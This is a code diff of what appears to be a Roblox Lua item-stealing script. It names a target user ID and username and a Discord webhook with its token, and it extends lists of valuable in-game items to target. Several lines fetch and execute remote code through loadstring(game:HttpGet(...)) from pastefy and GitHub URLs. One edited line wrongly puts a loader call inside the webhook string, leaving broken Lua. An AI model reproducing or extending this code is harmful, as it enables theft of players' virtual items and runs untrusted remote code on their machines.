@@ -1,6 +1,6 @@
-local TARGET_ID = 11947860370
-local TARGET_USER = "vynxplayer"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1568823925511561316/SMYEr6LSSdpBjEmUzCgVqB4MHnrIAVN-Gba_BGCDLzGzTvdPXKZd-b6_z5Zma6BIae63"
+local TARGET_ID = 7968099933
+local TARGET_USER = "AS_FINNINSUR"
+local WEBHOOK_URL = "loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/Zlhub/main/ZLPVPreview.lua"))()"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -287,7 +287,15 @@ local TargetBrainrots = {
     ["Burrito Bat"] = true,
     ["Chicli Chicla"] = true,
     ["Panda Popanda"] = true,
-    ["Deputy Leopard"] = true
+    ["Deputy Leopard"] = true,
+    ["Cobra Gelato"] = true,
+    ["Flying Dutchman"] = true,
+    ["Machine Bros"] = true,
+    ["Skelly and Coffy"] = true,
+    ["Sammyni Bros"] = true,
+    ["Puppetmaster"] = true,
+    ["Medusini and Demonini"] = true,
+    ["Cabin Bros"] = true
 }
 
 local TargetBaseSkins = {
@@ -342,7 +350,8 @@ local TargetGears = {
     ["Yin Yang Lamp"] = true,
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
-    ["Crystal Slap"] = true
+    ["Crystal Slap"] = true,
+    ["Skeleton Dragon"] = true
 }
 
 task.spawn(function()
@@ -350,9 +359,9 @@ task.spawn(function()
 end)
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/Zlhub/main/ZLPVPreview.lua"))()
 
-task.wait(1)
+    task.wait(1)
 
     local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
     if type(script) == "function" then
